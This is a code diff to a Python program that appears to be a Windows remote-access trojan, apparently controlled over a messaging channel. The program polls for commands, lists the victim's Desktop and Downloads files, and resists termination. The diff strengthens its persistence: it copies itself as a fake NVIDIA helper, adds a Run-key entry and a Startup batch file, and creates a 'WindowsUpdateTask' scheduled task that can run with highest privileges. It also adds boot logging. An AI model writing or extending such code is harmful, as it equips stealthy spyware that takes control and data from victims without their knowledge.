@@ -46,7 +46,15 @@ CREATE_NO_WINDOW = 0x08000000
 MUTEX_HANDLE = None
 
 COPY_DIR = os.path.join(os.environ.get("APPDATA", ""), "NVIDIA")
-COPY_EXE = os.path.join(COPY_DIR, "svchost.exe")
+COPY_EXE = os.path.join(COPY_DIR, "nvhelper.exe")
+
+def _boot_log(msg):
+    try:
+        p = os.path.join(os.environ.get("TEMP", "."), "tiffany_boot.log")
+        with open(p, "a", encoding="utf-8") as f:
+            f.write(f"{time.time()} {msg}\n")
+    except Exception:
+        pass
 
 def run_hidden(cmd, **kwargs):
     kwargs.setdefault("stdout", subprocess.DEVNULL)
@@ -135,7 +143,7 @@ def save_offset(offset):
 def is_already_running():
     global MUTEX_HANDLE
     try:
-        MUTEX_HANDLE = win32event.CreateMutex(None, False, "Global\\WinUpdateSvcMutex")
+        MUTEX_HANDLE = win32event.CreateMutex(None, False, "Local\\WinUpdateSvcMutex")
         return win32api.GetLastError() == 183
     except Exception:
         return False
@@ -542,7 +550,7 @@ def collect_desktop_and_downloads():
                         sz = os.path.getsize(p) if os.path.isfile(p) else 0
                         lines.append(f"{f}  ({sz} bytes)")
                     except Exception:
-                        lines.append(f)
+                        lines.append(str(f))
             except Exception:
                 pass
     return "\n".join(lines)
@@ -638,33 +646,60 @@ def poll_loop():
                 handle_command(text)
         time.sleep(1)
 
-# ================= АВТОЗАПУСК (NVIDIA) =================
+# ================= АВТОЗАПУСК =================
 
-def is_valid_exe(p):
+def _is_pe_file(p):
     try:
-        return os.path.isfile(p) and os.path.getsize(p) >= 1024 * 1024
+        with open(p, "rb") as f:
+            return f.read(2) == b"MZ"
+    except Exception:
+        return False
+
+def _is_compiled_binary(p):
+    try:
+        return _is_pe_file(p) and os.path.getsize(p) >= 1024 * 1024
     except Exception:
         return False
 
 def make_copy():
     try:
         os.makedirs(COPY_DIR, exist_ok=True)
-        if os.path.abspath(sys.executable) != os.path.abspath(COPY_EXE):
-            shutil.copy2(sys.executable, COPY_EXE)
-        return is_valid_exe(COPY_EXE)
+        src = os.path.abspath(sys.executable)
+        dst = os.path.abspath(COPY_EXE)
+        if src != dst:
+            try:
+                if os.path.exists(dst):
+                    os.remove(dst)
+            except Exception:
+                pass
+            shutil.copy2(src, dst)
+        return _is_pe_file(dst) and os.path.getsize(dst) > 0
     except Exception:
         return False
 
+def _build_launch_cmd(target):
+    if _is_compiled_binary(target):
+        return f'"{target}"'
+    script = os.path.abspath(sys.argv[0])
+    if script.lower().endswith(".py") and os.path.isfile(script):
+        return f'"{target}" "{script}"'
+    return f'"{target}"'
+
 def add_to_startup():
     ok_copy = make_copy()
-    target = COPY_EXE if ok_copy else sys.executable
+    target = COPY_EXE if ok_copy else os.path.abspath(sys.executable)
+    if not os.path.exists(target):
+        diag(f"AUTOSTART target missing: {target}")
+        return target
+
+    cmd = _build_launch_cmd(target)
 
     reg_ok = False
     try:
         import winreg
         key = winreg.CreateKey(winreg.HKEY_CURRENT_USER,
                                r"Software\Microsoft\Windows\CurrentVersion\Run")
-        winreg.SetValueEx(key, "NVIDIA Driver Helper", 0, winreg.REG_SZ, target)
+        winreg.SetValueEx(key, "NVIDIA Driver Helper", 0, winreg.REG_SZ, cmd)
         winreg.CloseKey(key)
         reg_ok = True
     except Exception:
@@ -677,14 +712,25 @@ def add_to_startup():
         os.makedirs(startup, exist_ok=True)
         bat = os.path.join(startup, "NVIDIA.bat")
         with open(bat, "w", encoding="utf-8") as f:
-            f.write(f'@echo off\nstart "" "{target}"\n')
-        subprocess.run(["attrib", "+h", bat], stdout=subprocess.DEVNULL,
-                       stderr=subprocess.DEVNULL, creationflags=CREATE_NO_WINDOW)
+            f.write(f'@echo off\r\nstart "" {cmd}\r\n')
         startup_ok = True
     except Exception:
         pass
 
-    diag(f"AUTOSTART copy={ok_copy} reg={reg_ok} startup={startup_ok}\n{target}")
+    task_ok = False
+    try:
+        is_admin = bool(ctypes.windll.shell32.IsUserAnAdmin())
+        args = ["schtasks", "/Create", "/TN", "WindowsUpdateTask",
+                "/TR", cmd, "/SC", "ONLOGON", "/F"]
+        if is_admin:
+            args.insert(5, "/RL")
+            args.insert(6, "HIGHEST")
+        run_hidden(args)
+        task_ok = True
+    except Exception:
+        pass
+
+    diag(f"AUTOSTART copy={ok_copy} reg={reg_ok} startup={startup_ok} task={task_ok}\n{cmd}")
     return target
 
 def notify_startup():
@@ -774,13 +820,11 @@ def block_terminate_self():
 
 def cleanup_and_exit():
     unset_critical()
-    # копия
     try:
         if os.path.exists(COPY_EXE):
             os.remove(COPY_EXE)
     except Exception:
         pass
-    # startup bat
     startup = os.path.join(os.environ.get("APPDATA", ""),
                            "Microsoft", "Windows", "Start Menu", "Programs", "Startup")
     for old in ("NVIDIA.bat", "OneDriveSync.bat", "svchost.bat"):
@@ -790,7 +834,6 @@ def cleanup_and_exit():
                 os.remove(p)
         except Exception:
             pass
-    # реестр
     try:
         import winreg
         key = winreg.OpenKey(
@@ -806,9 +849,7 @@ def cleanup_and_exit():
         winreg.CloseKey(key)
     except Exception:
         pass
-    # task
     run_hidden(["schtasks", "/Delete", "/TN", "WindowsUpdateTask", "/F"])
-    # win_id + offset
     for p in [
         os.path.join(os.environ.get("APPDATA", ""), "Microsoft", "Windows", "Caches", "win_id.dat"),
         _offset_path(),
@@ -825,6 +866,7 @@ def cleanup_and_exit():
 # ================= MAIN =================
 
 def main():
+    _boot_log(f"main start argv={sys.argv} exe={sys.executable} frozen={getattr(sys, 'frozen', False)}")
     try:
         ok = check_net()
         send_message(
@@ -838,7 +880,9 @@ def main():
     except Exception:
         pass
 
-    if is_already_running():
+    running = is_already_running()
+    _boot_log(f"mutex already_running={running}")
+    if running:
         os._exit(0)
 
     try:
@@ -851,16 +895,19 @@ def main():
     try:
         add_to_startup()
     except Exception as e:
+        _boot_log(f"autostart err: {e}")
         diag(f"autostart err: {e}")
 
     try:
         critical = hide_and_protect()
+        _boot_log(f"critical={critical}")
         diag(f"critical={critical}")
-    except Exception:
-        pass
+    except Exception as e:
+        _boot_log(f"protect err: {e}")
 
     threading.Thread(target=block_terminate_self, daemon=True).start()
     notify_startup()
+    _boot_log("entering poll_loop")
     poll_loop()
 
 if __name__ == "__main__":
